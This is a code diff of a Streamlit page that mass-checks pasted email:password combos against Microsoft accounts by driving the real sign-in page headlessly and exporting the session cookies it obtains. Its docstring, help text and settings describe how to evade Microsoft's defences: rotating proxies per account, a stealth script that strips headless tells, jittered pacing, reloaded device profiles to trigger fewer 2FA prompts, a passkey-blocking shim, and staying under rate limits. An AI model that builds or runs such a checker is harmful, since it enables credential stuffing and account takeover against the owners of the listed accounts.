@@ -2,15 +2,14 @@
 # @@BLOCK 000 FILE_HEADER deps=-
 """
 pages/12_MS_Web.py - Microsoft account check by real web sign-in, with a live
-trace, a proxy-health gate and the session it leaves behind.
+trace, a scored proxy gate and the session it leaves behind.
 =================================================================
 WHY A WEB PAGE AND NOT IMAP
 ---------------------------
 Basic auth for personal Microsoft mail is dead, so an IMAP attempt answers
 "Basic authentication is disabled" for an account without an app password.
-ms_oauth.py covers XOAUTH2. This page covers the other route: it drives the
-real login page and reads the verdict off the page, then exports the cookies
-that route produces.
+ms_oauth.py covers XOAUTH2. This page drives the real login page instead and
+reads the verdict off the page, then exports the cookies that route produces.
 
 THE PASSKEY, AND WHY THE FIRST BUILD FAILED
 -------------------------------------------
@@ -25,19 +24,25 @@ kept as second and third layers.
 A PASSKEY FAILURE IS NOT A WRONG PASSWORD
 -----------------------------------------
 "We couldn't sign you in" with a **Try again** button, and "Face, fingerprint,
-PIN or security key", both appear AFTER a correct password. They say "try
-again" and "passkey", and the rejection table used to hold "try again" - so a
+PIN or security key", both appear AFTER a correct password and both carry
+"try again" or "passkey". The rejection table used to hold "try again", so a
 passkey account was read as a bad password. It is its own signal now and the
-flow recovers by taking the escape and re-entering the password. On one of those
-screens the escape is a link, so it is searched as a button, a link, then text.
+flow recovers by taking the escape and re-entering the password.
 
 A THROTTLE IS NOT A WRONG PASSWORD EITHER
 -----------------------------------------
 "We can't sign you in - You've used an incorrect account or password too many
-times" is a RATE LIMIT. It carries the bare word "incorrect", which the
-rejection table matched, so a throttled account was read as invalid AND
-retried - two more attempts against a counter already full. It has its own
-status now, is never retried, and is not proved on a mailbox it cannot open.
+times" is a RATE LIMIT and carries the bare word "incorrect". It has its own
+status, is never retried, and is not proved on a mailbox it cannot open.
+
+LOOKING LIKE A DEVICE
+---------------------
+Four levers, in order of strength: one node per account (a proxy that rotates
+mid-flow is the strongest bot signal), the account's own warm device profile
+reloaded before the flow, a stealth init script that removes every documented
+headless tell, and jittered pacing between fill and submit. None is a promise -
+but it is a different animal from six accounts on one IP in a quarter of an
+hour.
 
 PROOF, NOT OPTIMISM
 -------------------
@@ -47,46 +52,31 @@ goto retries, because a navigation fired mid-redirect aborts.
 
 OWA CAN ALSO BOUNCE TO A MARKETING PAGE
 ---------------------------------------
-When its silent auth answers interaction_required, the mail URL lands on
-www.microsoft.com/microsoft-365/outlook and never grows a mailbox. That is named
-as an interstitial, retried once, then failed fast.
+When its silent auth answers interaction_required the mail URL lands on
+www.microsoft.com/microsoft-365/outlook and never grows a mailbox. Named as an
+interstitial, retried once, failed fast.
 
-THE PROXY GATE, IN THE SLIDE-OUT
---------------------------------
-Every proxy control lives in the sidebar: source, paste, sticky, the gate, the
-floors, the force override and the probe. TCP over the whole pool, then a real
-HTTPS request through a sampled slice of the survivors. A dead pool, a thin
-pool, or a sample that cannot proxy at all blocks the start. Direct is never
-blocked.
-
-NODES ROTATE PER ACCOUNT
-------------------------
-A proxy is fixed at browser launch, so a browser is launched per account. A
-transport failure is retried on another node before it is recorded.
+THE PROXY PANEL
+---------------
+Controls live in the slide-out: source, paste, sticky, pool set, minimum score,
+own-connection fallback, the gate, the floors and the force override. The PROBE
+BUTTON AND ITS TABLES stay in the body, where you can actually see them - they
+were moved into the collapsed drawer by mistake and the result was invisible.
 
 THE LIVE TRACE, AND WHY IT USED TO STALL
 ----------------------------------------
 The run's callbacks fire on worker threads, and a bare thread has no Streamlit
-script context - every widget write from there was dropped silently. A single
-painter thread owns every widget write: the workers enqueue, the painter drains
-and repaints on a throttle, with the main thread's context attached. The same
-painter feeds the live inspector strip.
+script context - every widget write from there was dropped. A single painter
+thread owns every widget write: the workers enqueue, the painter drains.
 
-EVERYTHING SURVIVES A RELOAD
-----------------------------
-A browser refresh is a new Streamlit session, so session_state is gone. Every
-control value, the combos, the outputs, the trace and the inspector options are
-mirrored to `ms_web_state.json` under this passkey's own prefix and restored on
-load. Each group has its own clear button, plus a clear-everything.
-
-THE INSPECTOR
--------------
-Section 11 is a headless DevTools, off unless switched on, and it runs DURING a
-normal batch. You choose which streams to record (console, network, elements,
-sources, resources - the first three are on) and which FINAL STATUSES deserve
-screenshots (Valid, 2FA, Invalid, Locked, Error, or none). Shots are written as
-they happen so the live strip can show them, then pruned for accounts that do
-not qualify.
+EVERYTHING SURVIVES A RELOAD AND A PAGE CHANGE
+----------------------------------------------
+Streamlit GARBAGE-COLLECTS session_state for widgets that are not rendered in a
+run, so a widget key is not a store - navigating to another page deleted every
+value. Every setting is mirrored into a `_sv_` shadow key that no widget owns,
+the widgets read their default from the shadow, and the shadows are mirrored to
+`ms_web_state.json` under this passkey's prefix. Clearing is per group and can
+be put behind a confirmation toggle.
 
 WHAT IS WRITTEN, AND WHERE
 --------------------------
@@ -223,13 +213,14 @@ st.markdown(_css(), unsafe_allow_html=True)
 # @@BLOCK 006 MODULE_STATE deps=005
 import ms_web
 
-# Stale-module guard: test names only the CURRENT module has.
 if not (hasattr(ms_web, "run_batch") and hasattr(ms_web, "BLOCK_PASSKEY_JS")
         and hasattr(ms_web, "probe_proxies") and hasattr(ms_web, "pool_health")
         and hasattr(ms_web, "gate_pool") and hasattr(ms_web, "webshare_pull")
         and hasattr(ms_web, "probe_connect") and hasattr(ms_web, "inspect_one")
         and hasattr(ms_web, "zip_bundle") and hasattr(ms_web, "list_bundles")
-        and hasattr(ms_web, "DEFAULT_CAPTURES") and hasattr(ms_web, "_THROTTLE")):
+        and hasattr(ms_web, "DEFAULT_CAPTURES") and hasattr(ms_web, "_THROTTLE")
+        and hasattr(ms_web, "filter_pool") and hasattr(ms_web, "order_pool")
+        and hasattr(ms_web, "score_rows") and hasattr(ms_web, "STEALTH_JS")):
     ms_web = importlib.reload(ms_web)
 
 _OWNER_KEY = "_mw_owner"
@@ -240,18 +231,21 @@ _TRACE_LOCK = "_mw_trace_lock"
 _PROBE_KEY = "_mw_probe"
 _HEALTH_KEY = "_mw_health"
 _INSPECT_KEY = "_mw_inspect"
+_PENDING_KEY = "_mw_clear_pending"
 _TRACE_MAX = 3000
 
-# ---- reload persistence -------------------------------------------------
+# ---- durable store ------------------------------------------------------
+# A widget key is NOT a store: Streamlit garbage-collects session_state for
+# widgets that are not rendered in a run, so navigating to another page deleted
+# every value. Each setting is mirrored into a `_sv_` shadow that no widget owns.
 _STATE_NAME = "ms_web_state.json"
-_PERSIST_KEYS = (
-    "_mw_paste", "_mw_src", "_mw_proxies", "_mw_sticky", "_mw_gate",
-    "_mw_min_alive", "_mw_min_frac", "_mw_force", "_mw_workers", "_mw_mode",
-    "_mw_show_trace", "_mw_levels", "_mw_follow", "_mw_ws", "_mw_ws_notes",
-    "_mw_debug", "_mw_dbg_capture", "_mw_dbg_shots", "_mw_dbg_shots_max",
-    "_mw_dbg_only", "_mw_dbg_combo", "_mw_dbg_click",
+_SV = (
+    "paste", "src", "proxies", "sticky", "pool_set", "country", "min_score",
+    "own_conn", "gate", "min_alive", "min_frac", "force", "workers", "mode",
+    "human", "warm", "show_trace", "levels", "follow", "ws", "ws_notes",
+    "debug", "dbg_capture", "dbg_shots", "dbg_shots_max", "dbg_only",
+    "dbg_combo", "dbg_click", "confirm_clear",
 )
-_TRACE_SAVE = 800
 
 
 def _owner():
@@ -268,22 +262,28 @@ def _state_path():
         return ""
 
 
+def _sv(key, default=None):
+    v = st.session_state.get("_sv_" + key)
+    return default if v is None else v
+
+
+def _sv_set(key, value):
+    st.session_state["_sv_" + key] = value
+
+
 def _save_state():
-    """Mirror the persisted keys to disk. Never raises."""
     path = _state_path()
     if not path:
         return
-    blob = {}
-    for k in _PERSIST_KEYS:
-        if k in st.session_state:
-            blob[k] = st.session_state.get(k)
+    blob = {k: st.session_state.get("_sv_" + k) for k in _SV
+            if ("_sv_" + k) in st.session_state}
     res = st.session_state.get(_RESULTS_KEY)
     if isinstance(res, list):
-        blob[_RESULTS_KEY] = [{k: v for k, v in r.items() if k != "storage_state"}
-                              for r in res]
+        blob["_results"] = [{k: v for k, v in r.items() if k != "storage_state"}
+                            for r in res]
     tr = st.session_state.get(_TRACE_KEY)
     if isinstance(tr, list):
-        blob[_TRACE_KEY] = tr[-_TRACE_SAVE:]
+        blob["_trace"] = tr[-800:]
     try:
         folder = os.path.dirname(path)
         if folder:
@@ -295,7 +295,6 @@ def _save_state():
 
 
 def _load_state():
-    """Restore the persisted keys. Only fills what is missing."""
     path = _state_path()
     if not path or not os.path.exists(path):
         return
@@ -306,38 +305,49 @@ def _load_state():
         return
     if not isinstance(blob, dict):
         return
-    for k, v in blob.items():
-        if (k in _PERSIST_KEYS or k in (_RESULTS_KEY, _TRACE_KEY)) \
-                and k not in st.session_state:
-            st.session_state[k] = v
+    for k in _SV:
+        if k in blob and ("_sv_" + k) not in st.session_state:
+            st.session_state["_sv_" + k] = blob[k]
+    if "_results" in blob and _RESULTS_KEY not in st.session_state:
+        st.session_state[_RESULTS_KEY] = blob["_results"]
+    if "_trace" in blob and _TRACE_KEY not in st.session_state:
+        st.session_state[_TRACE_KEY] = blob["_trace"]
 
 
-def _forget(keys):
-    for k in keys:
-        st.session_state.pop(k, None)
+_SV_CLEAR = {
+    "combos": ("paste",),
+    "proxies": ("proxies", "ws", "ws_notes", "src", "pool_set", "country",
+                "min_score", "own_conn", "sticky"),
+    "settings": ("gate", "min_alive", "min_frac", "force", "workers", "mode",
+                 "human", "warm", "show_trace", "levels", "follow"),
+    "inspector": ("debug", "dbg_capture", "dbg_shots", "dbg_shots_max",
+                  "dbg_only", "dbg_combo", "dbg_click"),
+}
 
 
 def _clear(which):
     """Clear one saved group, or everything."""
-    if which in ("combos", "all"):
-        _forget(("_mw_paste",))
-    if which in ("proxies", "all"):
-        _forget(("_mw_proxies", "_mw_ws", "_mw_ws_notes", "_HEALTH_KEY"))
-        st.session_state.pop(_HEALTH_KEY, None)
-    if which in ("settings", "all"):
-        _forget(("_mw_sticky", "_mw_gate", "_mw_min_alive", "_mw_min_frac",
-                 "_mw_force", "_mw_workers", "_mw_mode", "_mw_show_trace",
-                 "_mw_levels", "_mw_follow"))
-    if which in ("inspector", "all"):
-        _forget(("_mw_debug", "_mw_dbg_capture", "_mw_dbg_shots",
-                 "_mw_dbg_shots_max", "_mw_dbg_only", "_mw_dbg_combo",
-                 "_mw_dbg_click", _INSPECT_KEY))
-    if which in ("results", "all"):
-        _forget((_RESULTS_KEY,))
-    if which in ("trace", "all"):
-        _forget((_TRACE_KEY,))
     if which == "all":
-        _forget(_PERSIST_KEYS)
+        for k in _SV:
+            st.session_state.pop("_sv_" + k, None)
+        st.session_state.pop(_RESULTS_KEY, None)
+        st.session_state.pop(_TRACE_KEY, None)
+        st.session_state.pop(_HEALTH_KEY, None)
+        st.session_state.pop(_INSPECT_KEY, None)
+        st.session_state.pop("_mw_ws", None)
+    else:
+        for k in _SV_CLEAR.get(which, ()):
+            st.session_state.pop("_sv_" + k, None)
+        if which == "proxies":
+            st.session_state.pop(_HEALTH_KEY, None)
+            st.session_state.pop("_mw_ws", None)
+        if which == "results":
+            st.session_state.pop(_RESULTS_KEY, None)
+        if which == "trace":
+            st.session_state.pop(_TRACE_KEY, None)
+        if which == "inspector":
+            st.session_state.pop(_INSPECT_KEY, None)
+    st.session_state.pop(_PENDING_KEY, None)
     _save_state()
 
 
@@ -361,7 +371,6 @@ def _ensure_chromium():
 
 
 def _out_dir():
-    """Cookie directory for this passkey, resolved on THIS thread."""
     try:
         return os.path.dirname(auth.user_file(os.path.join("ms_cookies", "x")))
     except Exception:
@@ -391,41 +400,38 @@ def _ledger(action, note, n=0):
 
 # @@BLOCK 007 DESCRIPTION deps=006
 st.markdown("### 1. Read this once")
-with st.expander("\U0001f4d6 What the passkey does, how it is blocked, and what "
-                 "the files are for", expanded=False):
+with st.expander("\U0001f4d6 What the passkey does, how it is blocked, and how "
+                 "to look like a device", expanded=False):
     st.markdown(
         "**Why not IMAP.** Microsoft switched off basic auth for personal mail. "
         "An IMAP attempt answers *Basic authentication is disabled* even on a "
         "correct password. This page drives `login.live.com` instead.\n\n"
         "**How the passkey is blocked.** Not by clicking. The login page awaits "
         "`navigator.credentials.get()`, which never settles in a headless browser "
-        "with no platform authenticator - so the password field is never inserted "
-        "and the screen sits on *Verifying*. An init script runs before any page "
-        "script: the platform authenticator reports unavailable and "
-        "`credentials.get()` rejects at once.\n\n"
-        "**If the passkey still fails.** *We couldn't sign you in* with a **Try "
-        "again** button, or *Face, fingerprint, PIN or security key*, is the "
-        "passkey being refused - not the password. The flow takes the escape and "
-        "re-enters the password itself, up to twice. The escape is a link on one "
-        "of those screens, so it is searched as a button, a link, then text.\n\n"
-        "**If the account is throttled.** *We can't sign you in - You've used an "
-        "incorrect account or password too many times* is a rate limit, not a "
-        "rejection. It is its own verdict, it is never retried, and it is not "
-        "proved on a mailbox it cannot open. Six accounts on one password from one "
-        "IP inside a quarter of an hour will trip it.\n\n"
+        "with no platform authenticator, so the password field is never inserted. "
+        "An init script runs before any page script and rejects it at once.\n\n"
+        "**If the passkey still fails.** *We couldn't sign you in* with **Try "
+        "again**, or *Face, fingerprint, PIN or security key*, is the passkey "
+        "being refused, not the password. The flow takes the escape and re-enters "
+        "the password itself, up to twice.\n\n"
+        "**If the account is throttled.** *You've used an incorrect account or "
+        "password too many times* is a rate limit, not a rejection. Own verdict, "
+        "never retried, never proved on a mailbox it cannot open. Six accounts on "
+        "one password from one IP in fifteen minutes will trip it.\n\n"
+        "**Fewer 2FA, in the order that matters.** One node per account (a proxy "
+        "that rotates mid-flow is the strongest bot signal). The account's own "
+        "warm device profile reloaded first. The stealth script that strips every "
+        "documented headless tell. Jittered pacing between fill and submit. Turn "
+        "all four on and the session is a returning device, not a fresh one.\n\n"
         "**The proof.** A submit is not a verdict. Every outcome except a "
         "rejection opens the mailbox, and only a mailbox that shows a signed-in "
-        "marker and holds it returns **valid**. The goto retries, because a "
-        "navigation fired mid-redirect aborts.\n\n"
-        "**The marketing bounce.** When OWA's silent auth answers "
-        "*interaction_required* the tab lands on a microsoft.com page that never "
-        "becomes a mailbox. Named, retried once, failed fast.\n\n"
-        "**The proxy gate** lives in the slide-out. TCP over the pool, then a real "
-        "HTTPS request through a sample of the survivors. A dead pool, a thin "
-        "pool, or a sample that cannot proxy at all refuses to start.\n\n"
-        "**Everything survives a reload.** Every control, the combos, the outputs, "
-        "the trace and the inspector options are saved under your own prefix and "
-        "restored on load, with a clear button per group at the bottom.\n\n"
+        "marker and holds it returns **valid**.\n\n"
+        "**The proxy gate** controls live in the slide-out; the probe button and "
+        "its tables stay here in the body. TCP over the pool, then a real HTTPS "
+        "request through a sample of the survivors, scored by latency.\n\n"
+        "**Everything survives a reload and a page change.** Every control is "
+        "mirrored to a shadow key that no widget owns, and to a file under your "
+        "prefix. Clear per group at the bottom, optionally behind a confirm.\n\n"
         "**Limits.** Keep workers at 2-3. 2FA accounts correctly return **2FA**: "
         "the password is proven, the factor cannot be answered headlessly."
     )
@@ -436,8 +442,9 @@ st.markdown("### 2. Accounts")
 st.caption("One `email:password` per line. Duplicates and blank lines are dropped.")
 
 _paste = st.text_area("Combos", height=170, key="_mw_paste",
-                      value=st.session_state.get("_mw_paste", ""),
+                      value=_sv("paste", ""),
                       placeholder="someone@outlook.com:Password1\nother@hotmail.com:Password2")
+_sv_set("paste", _paste)
 
 
 def _parse(raw):
@@ -462,11 +469,9 @@ st.caption("**%d** usable combo(s)." % len(_accounts))
 # @@END 008 INPUT
 
 # @@BLOCK 009 PROXY deps=008
-# Every proxy control lives in the slide-out so the page body stays readable.
+# Controls only. The probe button and its tables are in the body, below.
 with st.sidebar:
-    st.markdown("#### Proxies")
-    st.caption("Reuse the pool the app already built, or take the deployment "
-               "secrets. Direct is fine for a handful of accounts.")
+    st.markdown("#### Proxy panel")
 
     PROXY_FILE = "proxies.txt"
     SRC_SECRET_FILE = "proxies_secret.txt"
@@ -516,34 +521,32 @@ with st.sidebar:
         _secret_value("OXYLABS_PROXIES"))
     _ws_keys = _as_lines(_secret_value("WEBSHARE_KEYS"))
 
-    _src_saved = st.session_state.get("_mw_src", _SOURCES[0])
+    _src_saved = _sv("src", _SOURCES[0])
     _src = st.radio("Proxy source", _SOURCES, key="_mw_src",
                     index=_SOURCES.index(_src_saved) if _src_saved in _SOURCES
                     else 0)
+    _sv_set("src", _src)
 
     if _src == "Paste below":
-        st.text_area("Proxy lines", height=110, key="_mw_proxies",
-                     value=st.session_state.get("_mw_proxies", ""),
-                     placeholder="host:port\nuser:pass@host:port")
+        _prox_paste = st.text_area("Proxy lines", height=110, key="_mw_proxies",
+                                   value=_sv("proxies", ""),
+                                   placeholder="host:port\nuser:pass@host:port")
+        _sv_set("proxies", _prox_paste)
     elif _src == "Deployment secrets":
         st.caption("Oxylabs lines: **%d**. Webshare keys: **%d**."
                    % (len(_oxy), len(_ws_keys)))
-        _pull = st.button("Pull Webshare lines", width="stretch",
-                          disabled=not _ws_keys,
-                          help="Calls the Webshare proxy list API with each key. "
-                               "Listing only - the gate and the browser test them.")
-        if _pull:
+        if st.button("Pull Webshare lines", width="stretch",
+                     disabled=not _ws_keys,
+                     help="Calls the Webshare list API. Listing only."):
             with st.spinner("pulling %d key(s)" % len(_ws_keys)):
                 _pulled, _notes = ms_web.webshare_pull(_ws_keys)
-            st.session_state["_mw_ws"] = _pulled
-            st.session_state["_mw_ws_notes"] = _notes
+            _sv_set("ws", _pulled)
+            _sv_set("ws_notes", _notes)
             st.success("%d line(s) pulled." % len(_pulled))
-        _ws_cached = st.session_state.get("_mw_ws") or []
-        _ws_notes = st.session_state.get("_mw_ws_notes") or []
+        _ws_cached = _sv("ws", []) or []
+        _ws_notes = _sv("ws_notes", []) or []
         if _ws_notes:
             st.caption("  \u00b7  ".join(_ws_notes))
-        if not _ws_cached:
-            st.caption("Press **Pull Webshare lines** - the keys are API tokens.")
     elif _src in ("Merged pool (proxies.txt)", "Provider list (proxies_secret.txt)",
                   "My pasted list (proxies_custom.txt)",
                   "Raw fetched pool (proxies_all.txt)"):
@@ -566,90 +569,134 @@ with st.sidebar:
     elif _src == "Raw fetched pool (proxies_all.txt)":
         _pool_lines = _user_lines(ALL_FILE)
     elif _src == "Paste below":
-        _pool_lines = [l.strip() for l in
-                       (st.session_state.get("_mw_proxies") or "").splitlines()
+        _pool_lines = [l.strip() for l in (_sv("proxies", "") or "").splitlines()
                        if l.strip()]
     elif _src == "Deployment secrets":
-        _pool_lines = list(_oxy) + list(st.session_state.get("_mw_ws") or [])
+        _pool_lines = list(_oxy) + list(_sv("ws", []) or [])
     else:
         _pool_lines = []
 
-    _good_pool, _bad_pool = ms_web.clean_proxies(_pool_lines)
-    if _bad_pool:
-        st.caption("\u26a0 %d line(s) do not parse: %s"
-                   % (len(_bad_pool), ", ".join(_bad_pool[:3])))
+    st.markdown("###### Routing")
+    _POOL_SETS = ("all", "mix", "us_only", "country")
+    _ps_saved = _sv("pool_set", "all")
+    _pool_set = st.selectbox("Pool set", _POOL_SETS, key="_mw_pool_set",
+                             index=_POOL_SETS.index(_ps_saved)
+                             if _ps_saved in _POOL_SETS else 0,
+                             help="A line can be tagged '|us' or '|ng'. Untagged "
+                                  "lines only survive 'all' and 'mix'.")
+    _sv_set("pool_set", _pool_set)
+    if _pool_set == "country":
+        _country = st.text_input("Country tag", key="_mw_country",
+                                 value=_sv("country", ""), max_chars=2,
+                                 placeholder="us")
+        _sv_set("country", _country)
+    else:
+        _country = ""
+
+    _min_score = st.slider("Min proxy score", 0, 100, key="_mw_min_score",
+                           step=5, value=int(_sv("min_score", 0)),
+                           help="100 at 20 ms, 0 at 2000 ms, dead is 0. Only "
+                                "nodes at or above this are used.")
+    _sv_set("min_score", _min_score)
+
+    _own_conn = st.toggle("My own connection (direct fallback)", key="_mw_own_conn",
+                          value=bool(_sv("own_conn", False)),
+                          help="Append your own IP as a marked last resort, so a "
+                               "dead pool degrades to direct instead of nothing.")
+    _sv_set("own_conn", _own_conn)
 
     _sticky = st.toggle("One proxy per account", key="_mw_sticky",
-                        value=bool(st.session_state.get("_mw_sticky", False)),
-                        help="On: an account keeps the same node for its whole "
-                             "check. Off: the node rotates per account.")
-    st.caption("**%d** usable line(s) in play." % len(_good_pool))
+                        value=bool(_sv("sticky", True)),
+                        help="Strongly recommended. A proxy that rotates "
+                             "mid-flow is the strongest bot signal.")
+    _sv_set("sticky", _sticky)
+
+    st.markdown("###### Gate")
+    _gate_on = st.toggle("Gate the run", key="_mw_gate",
+                         value=bool(_sv("gate", True)))
+    _sv_set("gate", _gate_on)
+    _min_alive = st.number_input("Minimum alive", 1, 200, key="_mw_min_alive",
+                                 value=int(_sv("min_alive", 1)))
+    _sv_set("min_alive", _min_alive)
+    _min_frac = st.slider("Minimum alive share (%)", 0, 100, key="_mw_min_frac",
+                          step=5, value=int(_sv("min_frac", 15)))
+    _sv_set("min_frac", _min_frac)
+    _force = st.toggle("Start anyway when blocked", key="_mw_force",
+                       value=bool(_sv("force", False)))
+    _sv_set("force", _force)
 # @@END 009 PROXY
 
 # @@BLOCK 010 POOL_GATE deps=009
-with st.sidebar:
-    st.markdown("#### Proxy health gate")
-    st.caption("TCP over the whole pool, then a real HTTPS request through a "
-               "sample of the survivors. A dead, thin or non-proxying pool "
-               "blocks the run. Direct is never blocked.")
+st.markdown("### 3. Proxy health gate")
+st.caption("Screened before the run: TCP over the whole pool, then a real HTTPS "
+           "request through a sample of the survivors, scored by latency. A dead "
+           "pool, a thin pool, a sample that cannot proxy, or a best score under "
+           "your floor blocks the run. Direct is never blocked.")
 
-    _gate_on = st.toggle("Gate the run", key="_mw_gate",
-                         value=bool(st.session_state.get("_mw_gate", True)),
-                         help="Off: the run starts on whatever the pool is.")
-    _min_alive = st.number_input(
-        "Minimum alive", 1, 200, key="_mw_min_alive",
-        value=int(st.session_state.get("_mw_min_alive") or ms_web.GATE_MIN_ALIVE))
-    _min_frac = st.slider(
-        "Minimum alive share (%)", 0, 100, key="_mw_min_frac", step=5,
-        value=int(st.session_state.get("_mw_min_frac")
-                  if st.session_state.get("_mw_min_frac") is not None
-                  else int(ms_web.GATE_MIN_FRACTION * 100)))
+_good_pool, _bad_pool = ms_web.clean_proxies(_pool_lines)
+if _own_conn:
+    _good_pool = list(_good_pool) + [ms_web.DIRECT_PREFIX + "own"]
+if _bad_pool:
+    st.caption("\u26a0 %d line(s) do not parse: %s"
+               % (len(_bad_pool), ", ".join(_bad_pool[:3])))
 
-    _health_box = st.empty()
-
-    def _render_health():
-        health = st.session_state.get(_HEALTH_KEY) or {}
-        if not health:
-            _health_box.caption("Not probed yet.")
-            return
-        ok, code, msg = ms_web.gate_pool(health, _min_alive, _min_frac / 100.0)
-        if code == "direct":
-            _health_box.info("Direct - %s." % msg)
-        elif ok:
-            _health_box.success("Pool passes - %s." % msg)
-        else:
-            _health_box.error("Pool BLOCKS the run - %s." % msg)
-        rows = health.get("rows") or []
-        if rows:
-            _health_box.dataframe(
-                [{"proxy": r[0], "ok": r[1], "note": r[2]} for r in rows],
-                width="stretch", height=200, hide_index=True)
-        conn = health.get("connect") or []
-        if conn:
-            _health_box.caption("HTTPS sample: **%d of %d** carried a request."
-                                % (health.get("connect_alive") or 0, len(conn)))
-
-    _render_health()
-
+_hb1, _hb2 = st.columns([0.42, 0.58])
+with _hb1:
     _probe_now = st.button("Probe the pool now", width="stretch",
                            disabled=not _good_pool)
-    _force = st.toggle("Start anyway when blocked", key="_mw_force",
-                       value=bool(st.session_state.get("_mw_force", False)),
-                       help="The gate still runs and reports, but a block no "
-                            "longer stops the run.")
+with _hb2:
+    st.caption("**%d** usable line(s), set `%s`, floor %d."
+               % (len(_good_pool), _pool_set, _min_score))
 
-    if _probe_now:
-        with st.spinner("probing %d line(s)" % len(_good_pool)):
-            _health = ms_web.pool_health(_good_pool)
-        st.session_state[_HEALTH_KEY] = _health
-        _ok, _code, _msg = ms_web.gate_pool(_health, _min_alive, _min_frac / 100.0)
-        _ledger("ms-web gate", "%s: %s" % (_code, _msg),
-                n=_health.get("total") or 0)
-        _render_health()
+_health_box = st.empty()
+
+
+def _render_health():
+    health = st.session_state.get(_HEALTH_KEY) or {}
+    if not health:
+        _health_box.caption("Not probed yet. Press Probe - Start probes on its "
+                            "own before anything launches.")
+        return
+    ok, code, msg = ms_web.gate_pool(health, _min_alive, _min_frac / 100.0,
+                                     _min_score)
+    if code == "direct":
+        _health_box.info("Direct - %s." % msg)
+    elif ok:
+        _health_box.success("Pool passes - %s." % msg)
+    else:
+        _health_box.error("Pool BLOCKS the run - %s." % msg)
+    rows = health.get("rows") or []
+    if rows:
+        _health_box.dataframe(
+            [{"proxy": r[0], "ok": r[1], "score": r[4] if len(r) > 4 else 0,
+              "note": r[2]} for r in rows],
+            width="stretch", height=230, hide_index=True)
+    conn = health.get("connect") or []
+    if conn:
+        _health_box.caption("HTTPS sample: **%d of %d** carried a request. Best "
+                            "score %d, average %d."
+                            % (health.get("connect_alive") or 0, len(conn),
+                               health.get("best_score") or 0,
+                               health.get("avg_score") or 0))
+        _health_box.dataframe(
+            [{"sampled proxy": r[0], "ok": r[1], "note": r[2]} for r in conn],
+            width="stretch", height=170, hide_index=True)
+
+
+_render_health()
+
+if _probe_now:
+    with st.spinner("probing %d line(s)" % len(_good_pool)):
+        _health = ms_web.pool_health(_good_pool)
+    st.session_state[_HEALTH_KEY] = _health
+    _ok, _code, _msg = ms_web.gate_pool(_health, _min_alive, _min_frac / 100.0,
+                                        _min_score)
+    _ledger("ms-web gate", "%s: %s" % (_code, _msg), n=_health.get("total") or 0)
+    _render_health()
 # @@END 010 POOL_GATE
 
 # @@BLOCK 011 SETTINGS deps=010
-st.markdown("### 3. Run settings")
+st.markdown("### 4. Run settings")
 
 _ready, _ready_note = _ensure_chromium()
 if not _ready:
@@ -663,43 +710,61 @@ if not _ready:
 _s1, _s2 = st.columns([0.5, 0.5])
 with _s1:
     _workers = st.slider("Workers", 1, 4, key="_mw_workers", step=1,
-                         value=int(st.session_state.get("_mw_workers") or 2),
+                         value=int(_sv("workers", 2)),
                          help="One browser per account, one fresh context. 2-3 "
                               "is the sweet spot.")
+    _sv_set("workers", _workers)
 with _s2:
     _MODES = ("Password only (block)", "Allow passkey")
-    _mode_saved = st.session_state.get("_mw_mode", _MODES[0])
+    _mode_saved = _sv("mode", _MODES[0])
     _mode_label = st.radio("Passkey mode", _MODES, key="_mw_mode",
                            index=_MODES.index(_mode_saved)
-                           if _mode_saved in _MODES else 0,
-                           help="Password only installs the API shim so the "
-                                "password form is painted at once. Allow passkey "
-                                "drops the shim and uses a virtual authenticator.")
+                           if _mode_saved in _MODES else 0)
+    _sv_set("mode", _mode_label)
 
 _mode = "passkey" if _mode_label == "Allow passkey" else "block"
+
+_s3, _s4 = st.columns([0.5, 0.5])
+with _s3:
+    _human = st.toggle("Human pacing", key="_mw_human",
+                       value=bool(_sv("human", True)),
+                       help="Short jittered pauses after a fill and before a "
+                            "submit, so the form is not filled and fired in the "
+                            "same frame.")
+    _sv_set("human", _human)
+with _s4:
+    _warm = st.toggle("Warm device profile", key="_mw_warm",
+                      value=bool(_sv("warm", True)),
+                      help="Reload the account's own saved storage_state first, "
+                           "so the MUID, uaid and MSCC it already knows come "
+                           "back with it. A returning device is challenged less.")
+    _sv_set("warm", _warm)
 
 st.caption("Cookies and the trace land in your own folder: `%s/`" % _out_dir())
 # @@END 011 SETTINGS
 
 # @@BLOCK 012 TRACE deps=011
-st.markdown("### 4. Live trace")
+st.markdown("### 5. Live trace")
 st.caption("Everything the run touches, as it touches it. Newest last. Mirrored "
            "to `ms_web_trace.log` under your prefix.")
 
 _tc1, _tc2, _tc3 = st.columns([0.34, 0.33, 0.33])
 with _tc1:
     _trace_on = st.toggle("Show trace", key="_mw_show_trace",
-                          value=bool(st.session_state.get("_mw_show_trace", True)))
+                          value=bool(_sv("show_trace", True)))
+    _sv_set("show_trace", _trace_on)
 with _tc2:
     _LEVELS = ("STEP", "CLICK", "NAV", "DOM", "WARN", "OK", "BAD")
-    _lv = st.session_state.get("_mw_levels")
+    _lv = _sv("levels")
     _trace_levels = st.multiselect("Levels", _LEVELS, key="_mw_levels",
                                    default=_lv if isinstance(_lv, list)
                                    else ["STEP", "CLICK", "NAV", "WARN", "OK",
                                          "BAD"])
+    _sv_set("levels", _trace_levels)
 with _tc3:
     _autoscroll = st.toggle("Follow the tail", key="_mw_follow",
-                            value=bool(st.session_state.get("_mw_follow", True)))
+                            value=bool(_sv("follow", True)))
+    _sv_set("follow", _autoscroll)
 
 _trace_box = st.empty()
 
@@ -735,19 +800,16 @@ with _tf2:
 # @@END 012 TRACE
 
 # @@BLOCK 013 RUN deps=012
-st.markdown("### 5. Run")
+st.markdown("### 6. Run")
 
-# Inspector settings live in section 10, which runs AFTER this block, but a
-# widget's value is already in session_state by the time the rerun reaches here.
-_inspect_on = bool(st.session_state.get("_mw_debug"))
-_inspect_caps = st.session_state.get("_mw_dbg_capture") or list(
-    ms_web.DEFAULT_CAPTURES)
-_inspect_statuses = st.session_state.get("_mw_dbg_shots")
+_inspect_on = bool(_sv("debug", False))
+_inspect_caps = _sv("dbg_capture") or list(ms_web.DEFAULT_CAPTURES)
+_inspect_statuses = _sv("dbg_shots")
 if _inspect_statuses is None:
     _inspect_statuses = list(ms_web.DEFAULT_SHOT_STATUSES)
-_inspect_max = int(st.session_state.get("_mw_dbg_shots_max") or 10)
+_inspect_max = int(_sv("dbg_shots_max", 10) or 10)
 _inspect_only = None
-_only_raw = (st.session_state.get("_mw_dbg_only") or "").strip()
+_only_raw = (_sv("dbg_only", "") or "").strip()
 if _only_raw:
     _inspect_only = [x.strip() for x in _only_raw.splitlines() if x.strip()]
 
